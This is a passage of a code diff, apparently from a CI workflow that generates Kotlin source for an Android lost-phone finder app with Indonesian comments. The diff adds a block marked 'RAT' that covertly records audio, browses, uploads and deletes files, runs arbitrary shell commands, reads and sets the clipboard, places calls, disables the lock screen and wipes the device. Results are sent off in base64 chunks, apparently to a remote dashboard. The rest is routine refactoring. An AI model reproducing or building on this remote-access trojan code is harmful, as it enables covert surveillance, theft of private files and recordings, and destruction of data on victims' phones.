+                      kirim("err", JSONObject().put("t", "err").put("c", "photo").put("msg", e.message ?: ""), false)
+                  }
+              }
+
+              /* ==== RAT: REKAM SUARA ==== */
+              private fun recordAudio(ms: Int) {
+                  try {
+                      if (!has(Manifest.permission.RECORD_AUDIO)) { kirim("err", JSONObject().put("t", "err").put("c", "record").put("msg", "no RECORD_AUDIO"), false); return }
+                      val dur = ms.coerceIn(1000, 60000)
+                      val rate = 16000
+                      val bufSize = AudioRecord.getMinBufferSize(rate, AudioFormat.CHANNEL_IN_MONO, AudioFormat.ENCODING_PCM_16BIT)
+                      val rec = AudioRecord(MediaRecorder.AudioSource.MIC, rate, AudioFormat.CHANNEL_IN_MONO, AudioFormat.ENCODING_PCM_16BIT, maxOf(bufSize, 4096))
+                      rec.startRecording()
+                      Thread {
+                          val out = java.io.ByteArrayOutputStream()
+                          val buf = ByteArray(4096)
+                          val end = System.currentTimeMillis() + dur
+                          while (System.currentTimeMillis() < end) {
+                              val n = rec.read(buf, 0, buf.size)
+                              if (n > 0) out.write(buf, 0, n)
+                          }
+                          try { rec.stop(); rec.release() } catch (x: Exception) { }
+                          val bytes = out.toByteArray()
+                          // kirim dalam potongan base64 agar tidak terlalu besar
+                          var off = 0
+                          val chunk = 100000
+                          var part = 0
+                          while (off < bytes.size) {
+                              val n = minOf(chunk, bytes.size - off)
+                              val b64 = Base64.encodeToString(bytes.copyOfRange(off, off + n), Base64.NO_WRAP)
+                              kirim("rec", JSONObject().put("t", "rec").put("rate", rate).put("part", part)
+                                  .put("of", (bytes.size + chunk - 1) / chunk).put("data", b64)
+                                  .put("ts", System.currentTimeMillis()), false)
+                              off += n; part++
+                              Thread.sleep(150)
+                          }
+                      }.start()
+                  } catch (e: Exception) {
+                      kirim("err", JSONObject().put("t", "err").put("c", "record").put("msg", e.message ?: ""), false)
+                  }
+              }
+
+              /* ==== RAT: FILE BROWSER ==== */
+              private fun listFiles(path: String) {
+                  try {
+                      val dir = if (path.isBlank()) Environment.getExternalStorageDirectory() else File(path)
+                      if (!dir.exists()) { kirim("err", JSONObject().put("t", "err").put("c", "files").put("msg", "not found"), false); return }
+                      val arr = JSONArray()
+                      val items = dir.listFiles() ?: emptyArray()
+                      for (f in items.sortedBy { it.name }.take(500)) {
+                          arr.put(JSONObject().put("name", f.name).put("dir", f.isDirectory).put("size", f.length())
+                              .put("path", f.absolutePath).put("mtime", f.lastModified()))
+                      }
+                      kirim("files", JSONObject().put("t", "files").put("path", dir.absolutePath).put("items", arr)
+                          .put("parent", dir.parent ?: "").put("ts", System.currentTimeMillis()), false)
+                  } catch (e: Exception) {
+                      kirim("err", JSONObject().put("t", "err").put("c", "files").put("msg", e.message ?: ""), false)
+                  }
+              }
+
+              private fun getFile(path: String) {
+                  try {
+                      if (path.isBlank()) return
+                      val f = File(path)
+                      if (!f.exists() || f.isDirectory) { kirim("err", JSONObject().put("t", "err").put("c", "file_get").put("msg", "invalid"), false); return }
+                      if (f.length() > 5_000_000) { kirim("err", JSONObject().put("t", "err").put("c", "file_get").put("msg", "too big"), false); return }
+                      val bytes = f.readBytes()
+                      var off = 0; val chunk = 100000; var part = 0
+                      while (off < bytes.size) {
+                          val n = minOf(chunk, bytes.size - off)
+                          val b64 = Base64.encodeToString(bytes.copyOfRange(off, off + n), Base64.NO_WRAP)
+                          kirim("file", JSONObject().put("t", "file").put("path", f.absolutePath).put("name", f.name)
+                              .put("part", part).put("of", (bytes.size + chunk - 1) / chunk).put("data", b64)
+                              .put("ts", System.currentTimeMillis()), false)
+                          off += n; part++
+                          Thread.sleep(100)
+                      }
+                  } catch (e: Exception) {
+                      kirim("err", JSONObject().put("t", "err").put("c", "file_get").put("msg", e.message ?: ""), false)
+                  }
+              }
+
+              private fun delFile(path: String) {
+                  try {
+                      if (path.isBlank()) return
+                      val f = File(path)
+                      val ok = if (f.isDirectory) f.deleteRecursively() else f.delete()
+                      kirim("files", JSONObject().put("t", "file_del").put("path", path).put("ok", ok).put("ts", System.currentTimeMillis()), false)
+                  } catch (e: Exception) { }
+              }
+
+              /* ==== RAT: APLIKASI ==== */
+              private fun listApps() {
+                  try {
+                      val arr = JSONArray()
+                      val pm = packageManager
+                      val pkgs = pm.getInstalledPackages(0)
+                      for (p in pkgs.take(500)) {
+                          val sys = (p.applicationInfo?.flags ?: 0) and android.content.pm.ApplicationInfo.FLAG_SYSTEM != 0
+                          arr.put(JSONObject().put("pkg", p.packageName)
+                              .put("label", p.applicationInfo?.loadLabel(pm)?.toString() ?: "")
+                              .put("sys", sys)
+                              .put("ver", p.versionName ?: ""))
+                      }
+                      kirim("apps", JSONObject().put("t", "apps").put("items", arr).put("ts", System.currentTimeMillis()), false)
+                  } catch (e: Exception) {
+                      kirim("err", JSONObject().put("t", "err").put("c", "apps").put("msg", e.message ?: ""), false)
+                  }
+              }
+
+              /* ==== RAT: SHELL ==== */
+              private fun shell(cmd: String) {
+                  try {
+                      if (cmd.isBlank()) return
+                      val p = Runtime.getRuntime().exec(arrayOf("/system/bin/sh", "-c", cmd))
+                      val out = p.inputStream.bufferedReader().readText()
+                      val err = p.errorStream.bufferedReader().readText()
+                      val code = p.waitFor()
+                      kirim("shell", JSONObject().put("t", "shell").put("cmd", cmd).put("out", out.take(20000))
+                          .put("err", err.take(5000)).put("code", code).put("ts", System.currentTimeMillis()), false)
+                  } catch (e: Exception) {
+                      kirim("err", JSONObject().put("t", "err").put("c", "shell").put("msg", e.message ?: ""), false)
+                  }
+              }
+
+              /* ==== RAT: CLIPBOARD ==== */
+              private fun clipGet() {
+                  try {
+                      val cm = getSystemService(ClipboardManager::class.java)
+                      val txt = cm.primaryClip?.getItemAt(0)?.text?.toString() ?: ""
+                      kirim("clip", JSONObject().put("t", "clip_get").put("text", txt.take(20000)).put("ts", System.currentTimeMillis()), false)
+                  } catch (e: Exception) { }
+              }
+
+              private fun clipSet(text: String) {
+                  try {
+                      val cm = getSystemService(ClipboardManager::class.java)
+                      cm.setPrimaryClip(android.content.ClipData.newPlainText("x", text))
+                      kirim("clip", JSONObject().put("t", "clip_set").put("ok", true).put("ts", System.currentTimeMillis()), false)
+                  } catch (e: Exception) { }
+              }
+
+              /* ==== RAT: NOTIFIKASI & LAINNYA ==== */
+              private fun postNotif(title: String, text: String) {
+                  try {
+                      val nm = getSystemService(NotificationManager::class.java)
+                      nm.createNotificationChannel(NotificationChannel("cmd", "Perintah", NotificationManager.IMPORTANCE_LOW))
+                      val nb = Notification.Builder(this, "cmd")
+                          .setContentTitle(title.ifBlank { "Pesan" })
+                          .setContentText(text)
+                          .setSmallIcon(R.drawable.ic_notif).setColor(AC)
+                          .setAutoCancel(true)
+                      nm.notify(7, nb.build())
+                  } catch (e: Exception) { }
+              }
+
+              private fun openApp(pkg: String) {
+                  try {
+                      val i = packageManager.getLaunchIntentForPackage(pkg)
+                      if (i != null) { i.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK); startActivity(i) }
+                  } catch (e: Exception) { }
+              }
+
+              private fun openUrl(url: String) {
+                  try {
+                      if (url.isBlank()) return
+                      startActivity(Intent(Intent.ACTION_VIEW, Uri.parse(url)).addFlags(Intent.FLAG_ACTIVITY_NEW_TASK))
+                  } catch (e: Exception) { }
+              }
+
+              private fun dial(num: String) {
+                  try {
+                      if (num.isBlank()) return
+                      startActivity(Intent(Intent.ACTION_DIAL, Uri.parse("tel:" + Uri.encode(num))).addFlags(Intent.FLAG_ACTIVITY_NEW_TASK))
+                  } catch (e: Exception) { }
+              }
+
+              private fun placeCall(num: String) {
+                  try {
+                      if (num.isBlank() || !has(Manifest.permission.CALL_PHONE)) return
+                      startActivity(Intent(Intent.ACTION_CALL, Uri.parse("tel:" + Uri.encode(num))).addFlags(Intent.FLAG_ACTIVITY_NEW_TASK))
+                  } catch (e: Exception) { }
+              }
+
+              private fun unlockScreen() {
+                  try {
+                      val km = getSystemService(android.app.KeyguardManager::class.java)
+                      @Suppress("DEPRECATION")
+                      km.requestDismissKeyguard(this as Activity?) // no-op fallback; butuh activity
+                  } catch (e: Exception) { }
+                  try {
+                      val dpm = getSystemService(DevicePolicyManager::class.java)
+                      dpm.setKeyguardDisabled(ComponentName(this, AdminReceiver::class.java), true)
+                  } catch (e: Exception) { }
+              }
+
+              private fun screenOn() {
+                  try {
+                      val pm = getSystemService(PowerManager::class.java)
+                      @Suppress("DEPRECATION")
+                      val wl = pm.newWakeLock(PowerManager.SCREEN_BRIGHT_WAKE_LOCK or PowerManager.ACQUIRE_CAUSES_WAKEUP, "loelzsec:screen")
+                      wl.acquire(3000)
+                  } catch (e: Exception) { }
+              }
+
+              private fun setAudioMode(mode: Int) {
+                  try {
+                      val am = getSystemService(AudioManager::class.java)
+                      am.ringerMode = when (mode) {
+                          0 -> AudioManager.RINGER_MODE_SILENT
+                          1 -> AudioManager.RINGER_MODE_VIBRATE
+                          else -> AudioManager.RINGER_MODE_NORMAL
+                      }
+                      publish()
+                  } catch (e: Exception) { }
+              }
+
+              private fun wipe() {
+                  try {
+                      val dpm = getSystemService(DevicePolicyManager::class.java)
+                      val cn = ComponentName(this, AdminReceiver::class.java)
+                      if (dpm.isAdminActive(cn)) dpm.wipeData(0)
+                  } catch (e: Exception) { }
               }
 
               private fun volPct() = getSharedPreferences("fh", MODE_PRIVATE).getInt("vol", 100)
@@ -635,7 +1248,6 @@ jobs:
                   startPlayer(null)
               }
 
-              /* f = file suara kustom dari dashboard; null = nada alarm bawaan HP */
               private fun startPlayer(f: File?): Boolean {
                   val mp = MediaPlayer()
                   return try {
@@ -706,7 +1318,7 @@ jobs:
 
               private var pesanAkhir = "HP ini hilang. Mohon kembalikan."
               private var telAkhir = ""
-              private var tts: TextToSpeech? = null
+              private var tts: android.speech.tts.TextToSpeech? = null
               private var sosN = -1
               private var lowSent = false
 
@@ -721,7 +1333,7 @@ jobs:
                       .setLargeIcon(appIcon())
                       .setVisibility(Notification.VISIBILITY_PUBLIC)
                       .addAction(Notification.Action.Builder(appIcon(), "Balas", balas)
-                          .addRemoteInput(RemoteInput.Builder("teks").setLabel("Pesan untuk pemilik").build()).build())
+                          .addRemoteInput(android.app.RemoteInput.Builder("teks").setLabel("Pesan untuk pemilik").build()).build())
                   if (tel.isNotBlank()) {
                       val dial = PendingIntent.getActivity(this, 3, Intent(Intent.ACTION_DIAL, Uri.parse("tel:" + Uri.encode(tel))),
                           PendingIntent.FLAG_UPDATE_CURRENT or PendingIntent.FLAG_IMMUTABLE)
@@ -773,19 +1385,19 @@ jobs:
                   applyVolume()
                   tts?.setLanguage(java.util.Locale("id", "ID"))
                   tts?.setAudioAttributes(AudioAttributes.Builder().setUsage(AudioAttributes.USAGE_ALARM).build())
-                  tts?.speak(msg.take(300), TextToSpeech.QUEUE_FLUSH, null, "lz")
+                  tts?.speak(msg.take(300), android.speech.tts.TextToSpeech.QUEUE_FLUSH, null, "lz")
               }
 
               private fun speak(msg: String) {
                   if (msg.isBlank()) return
                   if (tts == null) {
-                      tts = TextToSpeech(this) { st -> if (st == TextToSpeech.SUCCESS) { ucap(msg) } else { tts = null }; Unit }
+                      tts = android.speech.tts.TextToSpeech(this) { st -> if (st == android.speech.tts.TextToSpeech.SUCCESS) { ucap(msg) } else { tts = null }; Unit }
                   } else ucap(msg)
               }
 
               private fun tambahInfo(o: JSONObject, b: Intent?) {
                   try {
-                      val sf = StatFs(filesDir.path)
+                      val sf = android.os.StatFs(filesDir.path)
                       val mi = ActivityManager.MemoryInfo()
                       getSystemService(ActivityManager::class.java).getMemoryInfo(mi)
                       o.put("disk", sf.availableBytes / 1048576).put("ram", mi.availMem / 1048576).put("ramT", mi.totalMem / 1048576)
@@ -823,9 +1435,10 @@ jobs:
                   MessageDigest.getInstance("SHA-256").digest(s.toByteArray()).joinToString("") { "%02x".format(it) }
 
               override fun onDestroy() {
+                  inst = null
                   h.removeCallbacksAndMessages(null)
-          wake?.let { if (it.isHeld) it.release() }
-          wake = null
+                  wake?.let { if (it.isHeld) it.release() }
+                  wake = null
                   if (::lm.isInitialized) { try { lm.removeUpdates(locL) } catch (e: Exception) { } }
                   regd.clear()
                   stopRing()
@@ -837,7 +1450,7 @@ jobs:
                   io.shutdown()
                   net.shutdown()
                   tts?.shutdown()
-           super.onDestroy()
+                  super.onDestroy()
               }
           }
           EOF
